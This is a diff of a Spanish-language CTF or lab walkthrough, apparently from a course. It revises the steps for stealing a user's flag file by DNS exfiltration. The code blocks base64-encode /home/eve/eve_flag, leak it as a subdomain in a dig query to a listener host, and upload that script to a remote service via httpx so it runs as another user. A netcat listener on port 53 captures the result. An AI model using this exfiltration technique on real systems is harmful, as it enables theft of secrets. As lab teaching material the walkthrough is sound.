@@ -208,89 +208,47 @@ httpx -m POST -d user 'darleen' -d script "$(base64 ex.sh)" http://10.168.192.7:
 > subirlo a la VM.
 
 El flag suele entrar entero en una sola etiqueta DNS (límite 63 caracteres), así que no hace
-falta fragmentarlo: un solo `dig` con el flag en base64 como subdominio alcanza. Un solo script
-levanta el listener, sube y ejecuta `ex.sh` en la VM, y decodifica solo lo que capturó:
+falta fragmentarlo: un solo `dig` con el flag en base64 como subdominio alcanza. Dos terminales:
+una con el listener (te deja ver la query tal cual llega), la otra con el script.
 
-**Paso 0 — probar local primero** (como pide el tip de la consigna):
+📍 **Terminal 1 — listener** (dejarlo corriendo, vas a ver ahí la query cuando llegue):
 
 ```bash
-cat > /tmp/g2_flagcom_local_test.sh << 'EOF'
-#!/bin/bash
-set -e
-echo -n "TEST-FLAG-12345" > /tmp/prueba_flag
-
-: > /tmp/dns_capture_test.txt
-sudo nc -lvnup 53 >> /tmp/dns_capture_test.txt 2>&1 &
-NC_PID=$!
-sleep 1
-
-FLAG=$(cat /tmp/prueba_flag | base64 | tr -d '=\n')
-dig @127.0.0.1 "${FLAG}.exfil.test" >/dev/null 2>&1 || true
-
-sleep 1
-sudo kill "$NC_PID" 2>/dev/null || true
-sleep 1
-
-B64=$(grep -oE '[A-Za-z0-9+/=]+\.exfil\.test' /tmp/dns_capture_test.txt | head -1 | sed 's/\.exfil\.test$//')
-if [ -z "$B64" ]; then
-  echo "No encontre la query -- revisar a mano:"
-  cat /tmp/dns_capture_test.txt
-  exit 1
-fi
-echo "Capturado: $B64"
-echo "Decodificado:"
-echo "$B64" | base64 -d
-echo
-EOF
-chmod +x /tmp/g2_flagcom_local_test.sh
-/tmp/g2_flagcom_local_test.sh
+sudo nc -lvnup 53
 ```
 
-Si eso imprime `TEST-FLAG-12345`, el mecanismo anda — pasar al real contra la VM:
+📍 **Terminal 2 — antes de nada, prueba local** (como pide el tip de la consigna; apuntá el `dig`
+a `127.0.0.1` en vez de la IP de la VM para probar contra tu propio listener de arriba):
 
 ```bash
-cat > /tmp/g2_flagcom.sh << 'EOF'
-#!/bin/bash
-set -e
-sudo -v
+echo -n "TEST-FLAG-12345" > /tmp/prueba_flag
+FLAG=$(cat /tmp/prueba_flag | base64 | tr -d '=\n')
+dig @127.0.0.1 "${FLAG}.exfil.test"
+```
 
-: > /tmp/dns_capture.txt
-sudo nc -lvnup 53 >> /tmp/dns_capture.txt 2>&1 &
-NC_PID=$!
-sleep 1
+En la Terminal 1 debería aparecer una línea con `${FLAG}.exfil.test` donde `${FLAG}` es el base64
+de `TEST-FLAG-12345`. Si lo ves, el mecanismo anda — pasar al real contra la VM:
 
-cat > ex.sh << 'SCRIPT'
+📍 **Terminal 2 — real, contra la VM** (con el listener de la Terminal 1 reiniciado y corriendo):
+
+```bash
+cat > ex_eve.sh << 'EOF'
 #!/bin/sh
 FLAG=$(cat /home/eve/eve_flag | base64 | tr -d '=\n')
 dig @10.168.192.2 "${FLAG}.exfil.com"
-SCRIPT
-chmod +x ex.sh
-
-httpx -m POST -d user 'eve' -d script "$(base64 -w0 ex.sh)" http://10.168.192.7:80
-
-sleep 3
-sudo kill "$NC_PID" 2>/dev/null || true
-sleep 1
-
-B64=$(grep -oE '[A-Za-z0-9+/=]+\.exfil\.com' /tmp/dns_capture.txt | head -1 | sed 's/\.exfil\.com$//')
-if [ -z "$B64" ]; then
-  echo "No encontre la query en /tmp/dns_capture.txt -- revisar a mano:"
-  cat /tmp/dns_capture.txt
-  exit 1
-fi
-echo "Capturado: $B64"
-echo "Decodificado:"
-echo "$B64" | base64 -d
-echo
 EOF
-chmod +x /tmp/g2_flagcom.sh
-/tmp/g2_flagcom.sh
+chmod +x ex_eve.sh
+
+httpx -m POST -d user 'eve' -d script "$(base64 -w0 ex_eve.sh)" http://10.168.192.7:80
 ```
 
-> `sudo -v` al principio pide la contraseña una sola vez (para que `sudo nc` de fondo y `sudo kill`
-> no se cuelguen esperando input). Si el `grep` no encuentra nada, revisar `/tmp/dns_capture.txt`
-> a mano — puede que `nc` haya mostrado la query con otro formato de línea.
->
+En la Terminal 1 va a aparecer una línea con `<base64>.exfil.com`. Copiá ese `<base64>` (sin el
+`.exfil.com` final) y decodificalo:
+
+```bash
+echo "PEGAR_AQUI_EL_BASE64" | base64 -d
+```
+
 > Igual que en el ejercicio 3: si el scenario viene de un soft lockup / recién reiniciado, puede
 > fallar con timeout sin que sea culpa del script — reintentar o esperar a que la VM se estabilice.
 
